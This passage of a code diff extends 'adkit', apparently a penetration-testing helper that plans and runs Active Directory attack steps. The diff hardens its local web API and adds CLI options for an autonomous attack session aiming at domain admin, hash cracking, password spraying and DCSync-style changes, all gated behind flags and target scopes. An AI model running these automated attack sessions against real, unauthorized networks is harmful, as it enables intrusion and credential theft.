 function params(){return new URLSearchParams({have:q('have'),domain:q('domain'),dc:q('dc'),host:q('host'),
   user:q('user'),password:q('password'),hash:q('hash'),users_file:q('users_file'),ccache:q('ccache')})}
 async function plan(nextState){
   if(nextState){document.getElementById('have').value=nextState}
-  const r=await fetch('/api/next?'+params());
+  const r=await fetch('/api/next?'+params(),{headers:authHeaders()});
   const data=await r.json();
   const box=document.getElementById('steps'); box.innerHTML='';
   if(data.error){box.textContent=data.error;return}
@@ -1817,9 +3585,31 @@ async function plan(nextState){
     box.appendChild(div);
   }
 }
+async function search(){
+  const q=document.getElementById('search').value.trim(); if(!q) return;
+  const r=await fetch('/api/search?q='+encodeURIComponent(q),{headers:authHeaders()});
+  const data=await r.json(); const box=document.getElementById('results'); box.innerHTML='';
+  if(data.error){box.textContent=data.error;return}
+  for(const item of data.results){
+    const div=document.createElement('div'); div.className='step';
+    div.innerHTML='<b>'+item.name+'</b> <span class="muted">['+item.source+']</span><br>'+item.description;
+    box.appendChild(div);
+  }
+}
+async function history(){
+  const r=await fetch('/api/history',{headers:authHeaders()});
+  const data=await r.json(); const box=document.getElementById('results'); box.innerHTML='';
+  if(data.error){box.textContent=data.error;return}
+  for(const item of data.sessions){
+    const div=document.createElement('div'); div.className='step';
+    div.innerHTML='<b>'+item.id+'</b> <span class="muted">'+item.state+' -> '+item.goal+'</span><br>'+
+      (item.domain||'')+' @ '+(item.dc||'')+' <span class="muted">'+item.updated+'</span>';
+    box.appendChild(div);
+  }
+}
 async function run(cmd,state,target){
   const out=document.getElementById('out'); out.textContent='running: '+cmd+'\\n';
-  const r=await fetch('/api/run',{method:'POST',headers:{'Content-Type':'application/json'},
+  const r=await fetch('/api/run',{method:'POST',headers:authHeaders({'Content-Type':'application/json'}),
     body:JSON.stringify({cmd:cmd,have:state,domain:q('domain'),dc:q('dc'),host:q('host'),
       user:q('user'),password:q('password'),hash:q('hash'),users_file:q('users_file'),ccache:q('ccache')})});
   const data=await r.json();
@@ -1836,6 +3626,64 @@ plan();
 WEB_VALUE_KEYS = ("user", "password", "hash", "users_file", "ccache", "pfx")
 
 
+WEB_MAX_BODY = 64 * 1024
+WEB_LOOPBACK = {"127.0.0.1", "localhost", "::1"}
+
+
+def web_origin_allowed(origin: str | None, bind: str) -> bool:
+    """Reject browser POSTs from another site.
+
+    Requests without an Origin (curl, tests) are allowed; browsers set it on
+    cross-site POSTs. A same-origin page sends either the loopback host or the
+    configured bind address.
+    """
+    if not origin:
+        return True
+    try:
+        host = urlparse(origin).hostname or ""
+    except ValueError:
+        return False
+    return host in WEB_LOOPBACK or host == bind
+
+
+def web_token_ok(expected: str | None, provided: str | None) -> bool:
+    if not expected:
+        return True
+    return bool(provided) and hmac.compare_digest(str(provided), str(expected))
+
+
+def web_history(limit: int = 10) -> dict:
+    sessions = []
+    for path in list_sessions()[-max(1, min(limit, 50)):][::-1]:
+        try:
+            data = json.loads(path.read_text())
+        except (OSError, ValueError):
+            continue
+        values = data.get("values") or {}
+        sessions.append({"id": data.get("id") or path.stem,
+                         "state": data.get("state"), "goal": data.get("goal"),
+                         "updated": data.get("updated"),
+                         "domain": values.get("domain"),
+                         "dc": values.get("dc"),
+                         "artifacts": sorted((data.get("artifacts") or {}).keys())})
+    return {"schema_version": JSON_SCHEMA_VERSION, "sessions": sessions}
+
+
+@closes_connections
+def web_search(query: str, limit: int = 10) -> dict:
+    conn = connect()
+    args = SimpleNamespace(query=query or None, source=None, platform=None,
+                           kind=None, context=None, mitre=None, have=None,
+                           service=None, attack=None, exact=False, sort="rank")
+    rows = query_rows(conn, args)
+    conn.close()
+    return {"schema_version": JSON_SCHEMA_VERSION, "count": len(rows),
+            "results": [{"id": r["id"], "source": r["source"], "name": r["name"],
+                         "platform": r["platform"],
+                         "description": r["description"]}
+                        for r in rows[:max(1, min(limit, 50))]]}
+
+
 def web_plan(have, domain, dc, host, service=None, values=None):
     values = values or {}
     _text, steps = print_ladder(have, service, domain=domain, dc=dc, host=host, quiet=True)
@@ -1848,14 +3696,15 @@ def web_plan(have, domain, dc, host, service=None, values=None):
             missing.update(miss)
         out.append({"target": step["target"], "hint": step["hint"],
                     "commands": commands, "missing": sorted(missing),
-                    "recipes": step["recipes"], "more": step["more"]})
+                    "recipes": step["recipes"], "more": step["more"],
+                    "risk": step.get("risk", "read")})
     return {"state": ladder_key(have), "steps": out}
 
 
 def cmd_web(args):
     """Small local browser UI: choose what you hold, run the next step."""
-    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
     import urllib.parse
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
     class Handler(BaseHTTPRequestHandler):
         def log_message(self, *_args):
@@ -1866,8 +3715,23 @@ def cmd_web(args):
             self.send_response(code)
             self.send_header("Content-Type", ctype)
             self.send_header("Content-Length", str(len(data)))
+            self.send_header("X-Content-Type-Options", "nosniff")
+            self.send_header("Cache-Control", "no-store")
             self.end_headers()
             self.wfile.write(data)
+
+        def _authorized(self, query: str = "") -> bool:
+            origin = self.headers.get("Origin")
+            if not web_origin_allowed(origin, args.bind):
+                self._send(403, json.dumps({"error": "origin not allowed"}))
+                return False
+            provided = self.headers.get("X-ADKIT-Token")
+            if not provided and query:
+                provided = (urllib.parse.parse_qs(query).get("token") or [""])[0]
+            if not web_token_ok(args.token, provided):
+                self._send(401, json.dumps({"error": "token required"}))
+                return False
+            return True
 
         def _plan(self, query):
             params = {k: (v[0] if v else "") for k, v in
@@ -1882,17 +3746,53 @@ def cmd_web(args):
             if url.path == "/":
                 return self._send(200, WEB_HTML, "text/html; charset=utf-8")
             if url.path == "/api/next":
+                if not self._authorized(url.query):
+                    return None
                 try:
                     return self._send(200, json.dumps(self._plan(url.query)))
+                except SystemExit as exc:
+                    return self._send(400, json.dumps({"error": str(exc)}))
+            if url.path == "/api/history":
+                if not self._authorized(url.query):
+                    return None
+                return self._send(200, json.dumps(web_history()))
+            if url.path == "/api/search":
+                if not self._authorized(url.query):
+                    return None
+                params = {k: (v[0] if v else "") for k, v in
+                          urllib.parse.parse_qs(url.query).items()}
+                try:
+                    limit = int(params.get("limit") or 10)
+                except ValueError:
+                    limit = 10
+                try:
+                    return self._send(200, json.dumps(
+                        web_search(params.get("q") or "", limit)))
                 except SystemExit as exc:
                     return self._send(400, json.dumps({"error": str(exc)}))
             return self._send(404, json.dumps({"error": "not found"}))
 
         def do_POST(self):
-            if self.path != "/api/run":
+            url = urllib.parse.urlparse(self.path)
+            if url.path != "/api/run":
                 return self._send(404, json.dumps({"error": "not found"}))
-            length = int(self.headers.get("Content-Length") or 0)
-            payload = json.loads(self.rfile.read(length) or b"{}")
+            if not self._authorized(url.query):
+                return None
+            ctype = (self.headers.get("Content-Type") or "").split(";", 1)[0].strip()
+            if ctype != "application/json":
+                return self._send(415, json.dumps({"error": "JSON body required"}))
+            try:
+                length = int(self.headers.get("Content-Length") or 0)
+            except ValueError:
+                return self._send(400, json.dumps({"error": "bad content length"}))
+            if length <= 0 or length > WEB_MAX_BODY:
+                return self._send(413, json.dumps({"error": "request body too large"}))
+            try:
+                payload = json.loads(self.rfile.read(length) or b"{}")
+            except (ValueError, json.JSONDecodeError):
+                return self._send(400, json.dumps({"error": "invalid JSON"}))
+            if not isinstance(payload, dict):
+                return self._send(400, json.dumps({"error": "JSON object required"}))
             cmd = (payload.get("cmd") or "").strip()
             query = urllib.parse.urlencode({
                 "have": payload.get("have") or "no_creds",
@@ -1902,10 +3802,21 @@ def cmd_web(args):
                 **{k: payload.get(k) or "" for k in WEB_VALUE_KEYS},
             })
             plan = self._plan(query)
-            allowed = [c for step in plan["steps"] for c in step["commands"]]
+            allowed = {c: step for step in plan["steps"] for c in step["commands"]}
             if cmd not in allowed:
                 return self._send(400, json.dumps(
                     {"error": "command is not in the current plan"}))
+            step = allowed[cmd]
+            if not risk_allowed(step.get("risk", "read"), False, args.allow_changes):
+                return self._send(403, json.dumps(
+                    {"error": f"{step['risk']} step blocked; start web with --allow-changes"}))
+            scopes = parse_scopes(args.targets)
+            violation = scope_violation(payload.get("domain"),
+                                        [payload.get("dc"), payload.get("host")],
+                                        [cmd], scopes)
+            if violation:
+                return self._send(403, json.dumps(
+                    {"error": f"{violation} is outside --targets"}))
             try:
                 output = run_command(cmd, args.timeout)
             except subprocess.TimeoutExpired:
@@ -1918,7 +3829,15 @@ def cmd_web(args):
             }))
 
     server = ThreadingHTTPServer((args.bind, args.port), Handler)
+    if args.bind not in WEB_LOOPBACK and args.bind != "127.0.0.1":
+        print(f"warning: binding {args.bind}; the API can run ladder commands. "
+              "Use a token and a trusted network.", file=sys.stderr)
     print(f"adkit web on http://{args.bind}:{args.port}  (Ctrl-C to stop)")
+    if args.token:
+        print(f"  open http://{args.bind}:{args.port}/?token=<your token>")
+    if not args.allow_changes:
+        print("  write/privilege steps are blocked; add --allow-changes to enable them")
+
     try:
         server.serve_forever()
     except KeyboardInterrupt:
@@ -1927,30 +3846,43 @@ def cmd_web(args):
 
 def cmd_widget(args):
     shell = args.shell or Path(os.environ.get("SHELL", "/bin/bash")).name
-    template = WIDGET_ZSH if "zsh" in shell else WIDGET_BASH
+    if "powershell" in shell or "pwsh" in shell:
+        template = WIDGET_POWERSHELL
+    elif "zsh" in shell:
+        template = WIDGET_ZSH
+    else:
+        template = WIDGET_BASH
     print(template.replace("{{PY}}", shlex.quote(sys.executable))
                   .replace("{{SCRIPT}}", shlex.quote(str(Path(__file__).resolve()))), end="")
 
 
+@closes_connections
 def cmd_facets(args):
     conn = connect()
     kinds = [args.kind] if args.kind else ["items", "services", "attacks"]
+    payload = []
     for kind in kinds:
         rows = conn.execute(
             "SELECT * FROM facets WHERE fkind = ? ORDER BY key", (kind,)
         ).fetchall()
+        payload.extend({"kind": kind, "key": row["key"], "label": row["label"],
+                        "description": row["description"]} for row in rows)
+        if args.json:
+            continue
         print(f"== {kind} ({len(rows)}) ==")
         for row in rows:
             print(f"  {row['key']:<22} {clip(row['description'], 100)}")
         print()
+    if args.json:
+        print(json.dumps({"schema_version": JSON_SCHEMA_VERSION,
+                          "facets": payload}, indent=2))
 
 
+@closes_connections
 def cmd_stats(args):
     conn = connect()
     meta = dict(conn.execute("SELECT key, value FROM meta").fetchall())
-    print(f"index: {DB}")
-    print(f"built: {meta.get('built_at', 'unknown')}")
-    print(f"commits: {meta.get('commits', '{}')}\n")
+    sources = []
     for row in conn.execute(
         "SELECT source, COUNT(*) n FROM entries GROUP BY source ORDER BY source"
     ):
@@ -1958,17 +3890,35 @@ def cmd_stats(args):
             "SELECT COUNT(*) FROM techniques t JOIN entries e ON e.id = t.entry_id"
             " WHERE e.source = ?", (row["source"],)
         ).fetchone()[0]
-        print(f"  {row['source']:<10} {row['n']:>4} entries  {techs:>5} techniques")
-    print(f"\n  {'total':<10} {conn.execute('SELECT COUNT(*) FROM entries').fetchone()[0]:>4}"
-          f" entries  {conn.execute('SELECT COUNT(*) FROM techniques').fetchone()[0]:>5} techniques")
-    print("\ntop technique kinds:")
-    for row in conn.execute(
+        sources.append({"source": row["source"], "entries": row["n"],
+                        "techniques": techs})
+    kinds = [{"kind": row["kind"], "count": row["n"]} for row in conn.execute(
         "SELECT kind, COUNT(*) n FROM techniques WHERE kind != ''"
-        " GROUP BY kind ORDER BY n DESC LIMIT 10"
-    ):
-        print(f"  {row['n']:>5}  {row['kind']}")
+        " GROUP BY kind ORDER BY n DESC LIMIT 10")]
+    total_entries = conn.execute("SELECT COUNT(*) FROM entries").fetchone()[0]
+    total_techs = conn.execute("SELECT COUNT(*) FROM techniques").fetchone()[0]
+    if args.json:
+        print(json.dumps({
+            "schema_version": JSON_SCHEMA_VERSION,
+            "index": str(DB), "meta": meta, "sources": sources,
+            "total": {"entries": total_entries, "techniques": total_techs},
+            "top_kinds": kinds,
+        }, indent=2))
+        return
+    print(f"index: {DB}")
+    print(f"schema: {meta.get('schema_version', 'legacy')}")
+    print(f"built: {meta.get('built_at', 'unknown')}")
+    print(f"commits: {meta.get('commits', '{}')}\n")
+    for row in sources:
+        print(f"  {row['source']:<10} {row['entries']:>4} entries  "
+              f"{row['techniques']:>5} techniques")
+    print(f"\n  {'total':<10} {total_entries:>4} entries  {total_techs:>5} techniques")
+    print("\ntop technique kinds:")
+    for row in kinds:
+        print(f"  {row['count']:>5}  {row['kind']}")
 
 
+@closes_connections
 def cmd_export(args):
     conn = connect()
     out = []
@@ -2003,22 +3953,37 @@ def main(argv=None):
         prog="adkit",
         description="Offline privesc, LOLBAS, Active Directory and methodology reference.",
     )
+    parser.add_argument("--version", action="version", version=f"adkit {__version__}")
+    parser.add_argument("--config", help="config file (default: ~/.config/adkit/config.yml)")
+    parser.add_argument("--profile", help="named config profile")
     sub = parser.add_subparsers(dest="cmd", required=True)
 
     p = sub.add_parser("build", help="clone/refresh sources and (re)build the index")
     p.add_argument("--refresh", action="store_true", help="git pull existing checkouts first")
+    p.add_argument("--full", action="store_true", help="ignore the per-source parse cache")
     p.set_defaults(func=cmd_build)
 
     def search_args(p):
         p.add_argument("query", nargs="*", default=None, help="search terms")
-        p.add_argument("-s", "--source", choices=sorted(REPOS), help="limit to one project")
+        p.add_argument("-s", "--source", action="append", choices=sorted(REPOS),
+                       help="limit to a project (repeatable)")
         p.add_argument("-p", "--platform", help="linux | windows")
         p.add_argument("-k", "--kind", help="technique kind, e.g. shell, Download")
-        p.add_argument("-c", "--context", help="execution context, e.g. sudo, suid")
+        p.add_argument("-c", "--context", action="append",
+                       help="execution context, e.g. sudo, suid (repeatable)")
+        p.add_argument("--mitre", action="append", help="MITRE technique id (repeatable)")
         p.add_argument("--have", help="WADComs 'you have': creds, hash, tgt, shell ...")
         p.add_argument("--service", help="WADComs service, e.g. SMB, LDAP")
         p.add_argument("--attack", help="WADComs attack type, e.g. PrivEsc, Enumeration")
         p.add_argument("-n", "--limit", type=int, default=15)
+        p.add_argument("--offset", type=int, default=0, help="skip N matches")
+        p.add_argument("--sort", choices=["rank", "name", "source"], default="rank")
+        p.add_argument("--exact", action="store_true", help="exact entry name only")
+        p.add_argument("--dedupe", action="store_true",
+                       help="one result per tool, even across sources")
+        p.add_argument("--count-only", action="store_true", help="print the match count")
+        p.add_argument("--tag", action="append",
+                       help="only entries carrying this local tag (repeatable)")
         p.add_argument("--tech-limit", type=int, default=2,
                        help="commands shown per entry in search results")
         p.add_argument("--json", action="store_true")
@@ -2052,6 +4017,10 @@ def main(argv=None):
     p.add_argument("--attack", help="PrivEsc, Enumeration, LateralMovement, ...")
     p.add_argument("--next", action="store_true",
                    help="show what this credential type unlocks next")
+    p.add_argument("--safe", action="store_true",
+                   help="with --next, hide write/privilege transitions")
+    p.add_argument("--json", action="store_true",
+                   help="with --next, print the plan as JSON")
     p.add_argument("--save", action="store_true",
                    help="append this step to the runbook (with --next)")
     p.add_argument("--runbook", help="runbook path (default: data/runbook.md)")
@@ -2059,22 +4028,71 @@ def main(argv=None):
     p.set_defaults(func=cmd_ad, source=None, platform=None, kind=None, context=None,
                   json=False)
 
+    p = sub.add_parser("path", help="find a ranked route between ladder states")
+    p.add_argument("--from", dest="start", default="no_creds",
+                   help="starting state (default: no_creds)")
+    p.add_argument("--to", required=True, help="goal state, e.g. hash or shell")
+    p.add_argument("--avoid", help="comma-separated risk classes to avoid: read,credential,write,privilege")
+    p.add_argument("--safe", action="store_true", help="exclude write/privilege edges")
+    p.add_argument("--commands", action="store_true", help="show each edge's commands")
+    p.add_argument("--domain", help="substitute the lab domain")
+    p.add_argument("--dc", help="substitute the DC IP(s)")
+    p.add_argument("--host", help="substitute the workstation IP(s)")
+    p.add_argument("--json", action="store_true")
+    p.set_defaults(func=cmd_path)
+
     p = sub.add_parser("doctor", help="check the tooling the AD ladder needs on this host")
     p.add_argument("--dc", help="also probe a domain controller (88/389/445); comma-separated "
                                 "list accepted")
+    p.add_argument("--json", action="store_true")
     p.set_defaults(func=cmd_doctor)
 
+    p = sub.add_parser("selfcheck", help="prove this install works here: python, index, "
+                                         "lock, clipboard, helpers")
+    p.add_argument("--json", action="store_true")
+    p.set_defaults(func=cmd_selfcheck)
+
+    p = sub.add_parser("fetch", help="pull an artifact from HTTPS, a cloud object URL "
+                                      "or SSH and record it locally")
+    p.add_argument("target", nargs="?",
+                   help="https:// URL, s3:// | gs:// | az:// object, or user@host:/path")
+    p.add_argument("--transport", choices=["auto", "http", "ssh"], default="auto")
+    p.add_argument("--header", action="append",
+                   help="extra request header 'Name: value' (repeatable)")
+    p.add_argument("--token-env",
+                   help="send 'Authorization: Bearer $VAR' read from this environment variable")
+    p.add_argument("--mirror", action="append",
+                   help="fallback target tried when the primary fails (repeatable)")
+    p.add_argument("--sha256", help="require the fetched bytes to have this digest")
+    p.add_argument("--max-bytes", type=int, default=25 * 1024 * 1024,
+                   help="refuse objects larger than this (default: 25 MiB)")
+    p.add_argument("--timeout", type=float, default=30.0,
+                   help="connect/read timeout per attempt in seconds")
+    p.add_argument("--retries", type=int, default=2,
+                   help="extra passes over the target list (default: 2)")
+    p.add_argument("--allow-http", action="store_true",
+                   help="permit plain http; only for an isolated lab segment")
+    p.add_argument("--insecure", action="store_true",
+                   help="skip TLS verification (prints a warning)")
+    p.add_argument("--trust-host", action="store_true",
+                   help="accept an unseen SSH host key (StrictHostKeyChecking=accept-new)")
+    p.add_argument("--output", help="also copy the fetched object to this path (0600)")
+    p.add_argument("--list", action="store_true", help="show the intake manifest")
+    p.add_argument("--json", action="store_true")
+    p.set_defaults(func=cmd_fetch)
+
     p = sub.add_parser("validate", help="probe every ladder step against a DC and report what works")
-    p.add_argument("--dc", required=True, help="DC IP(s), comma-separated")
+    p.add_argument("--dc", help="DC IP(s), comma-separated (or config/env)")
     p.add_argument("--domain", help="lab domain, substituted into the probed commands")
     p.add_argument("--have", help="only this ladder state (default: all states)")
     p.add_argument("--timeout", type=float, default=2.0, help="TCP probe timeout per port")
+    p.add_argument("--json", action="store_true")
     p.set_defaults(func=cmd_validate)
 
     p = sub.add_parser("session", help="walk the ladder, run each step and advance on its output")
     p.add_argument("--have", default="no_creds", help="starting ladder state")
-    p.add_argument("--domain", required=True, help="lab domain")
-    p.add_argument("--dc", required=True, help="DC IP(s); the first is used")
+    p.add_argument("--domain", help="lab domain (or config/env)")
+    p.add_argument("--dc", help="DC IP(s); the first is used (or config/env)")
     p.add_argument("--host", help="workstation IP for shell transitions")
     p.add_argument("--user", help="account name to fill into commands")
     p.add_argument("--password", help="plaintext password")
@@ -2083,15 +4101,35 @@ def main(argv=None):
     p.add_argument("--users-file", help="username list for roasting/spraying")
     p.add_argument("--ccache", help="Kerberos ccache file")
     p.add_argument("--service", help="prefer this transport (SMB, Kerberos, WinRM ...)")
-    p.add_argument("--goal", choices=["tgt", "hash", "shell"], default="hash")
+    p.add_argument("--goal", choices=["tgt", "hash", "shell", "local_admin",
+                                      "domain_admin"], default="hash")
     p.add_argument("--crack", action="store_true",
                    help="crack AS-REP/TGS hashes with hashcat and keep going")
     p.add_argument("--wordlist", default="/usr/share/wordlists/rockyou.txt",
                    help="wordlist for --crack")
     p.add_argument("--timeout", type=float, default=300, help="per-command timeout")
     p.add_argument("--yes", action="store_true", help="run steps without asking")
+    p.add_argument("--autonomous", action="store_true",
+                   help="unattended run: implies --yes, never reads stdin, exits "
+                        "0 goal / 3 stalled / 4 policy-blocked")
+    p.add_argument("--events", help="append a JSONL event journal to this path")
+    p.add_argument("--max-steps", type=int, default=0,
+                   help="stop after N executed commands (0 = unlimited)")
+    p.add_argument("--safe", action="store_true",
+                   help="only run read/credential steps")
+    p.add_argument("--allow-changes", action="store_true",
+                   help="allow write/privilege steps (DCSync, RBCD, shadow credentials)")
+    p.add_argument("--targets", help="comma-separated CIDRs/domains the session may touch")
     p.add_argument("--dry-run", action="store_true", help="show the plan, run nothing")
+    p.add_argument("--resume", nargs="?", const="last",
+                   help="resume a saved session (default: last)")
+    p.add_argument("--list-sessions", action="store_true",
+                   help="list saved session ids and exit")
+    p.add_argument("--session-id", help="id for a new checkpoint")
+    p.add_argument("--json", action="store_true", help="with --dry-run, print the plan as JSON")
     p.add_argument("--no-save", action="store_true", help="do not log to the runbook")
+    p.add_argument("--no-redact", action="store_true",
+                   help="write literal credentials to the runbook (lab use only)")
     p.add_argument("--runbook", help="runbook path (default: data/runbook.md)")
     p.set_defaults(func=cmd_session)
 
@@ -2099,26 +4137,60 @@ def main(argv=None):
     p.add_argument("--bind", default="127.0.0.1", help="interface to listen on")
     p.add_argument("--port", type=int, default=8765)
     p.add_argument("--timeout", type=float, default=300, help="per-command timeout")
+    p.add_argument("--token", help="require this token on API requests "
+                                    "(open /?token=... in the browser)")
+    p.add_argument("--allow-changes", action="store_true",
+                   help="allow write/privilege steps from the UI")
+    p.add_argument("--targets", help="comma-separated CIDRs/domains the UI may touch")
     p.set_defaults(func=cmd_web)
 
     p = sub.add_parser("widget", help="print a Ctrl-G shell binding that yanks a command")
-    p.add_argument("--shell", choices=["zsh", "bash"])
+    p.add_argument("--shell", choices=["zsh", "bash", "powershell"])
     p.set_defaults(func=cmd_widget)
+
+    p = sub.add_parser("completion", help="print shell completion for bash, zsh or fish")
+    p.add_argument("shell", choices=["bash", "zsh", "fish"])
+    p.set_defaults(func=cmd_completion)
 
     p = sub.add_parser("facets", help="list WADComs 'have', services and attack types")
     p.add_argument("kind", nargs="?", choices=["items", "services", "attacks"])
+    p.add_argument("--json", action="store_true")
     p.set_defaults(func=cmd_facets)
 
     p = sub.add_parser("stats", help="index contents and freshness")
+    p.add_argument("--json", action="store_true")
     p.set_defaults(func=cmd_stats)
+
+    p = sub.add_parser("config", help="read or write defaults and profiles")
+    p.add_argument("action", choices=["path", "list", "get", "set", "unset"])
+    p.add_argument("key", nargs="?",
+                   help="key, e.g. domain or profiles.goad.domain")
+    p.add_argument("value", nargs="?")
+    p.set_defaults(func=cmd_config)
+
+    p = sub.add_parser("tag", help="local entry tags for engagement shortlists")
+    p.add_argument("action", choices=["add", "remove", "list"])
+    p.add_argument("name", nargs="?", help="entry name, e.g. certipy")
+    p.add_argument("tags", nargs="*", help="tags to add or remove")
+    p.add_argument("--json", action="store_true")
+    p.set_defaults(func=cmd_tag)
 
     p = sub.add_parser("export", help="dump the whole index as JSON")
     p.add_argument("-o", "--out", help="write to file instead of stdout")
     p.set_defaults(func=cmd_export)
 
+    p = sub.add_parser("report", help="export the runbook as a redacted report")
+    p.add_argument("--runbook", help="runbook path (default: data/runbook.md)")
+    p.add_argument("--session", help="session id to include checkpoint metadata")
+    p.add_argument("--format", choices=["md", "html", "json"], default="md")
+    p.add_argument("--title", default="adkit engagement report")
+    p.add_argument("-o", "--out", help="write to a file instead of stdout")
+    p.set_defaults(func=cmd_report)
+
     args = parser.parse_args(argv)
     if isinstance(getattr(args, "query", None), list):
         args.query = " ".join(args.query) or None
+    apply_config(args)
     args.func(args)
 
 
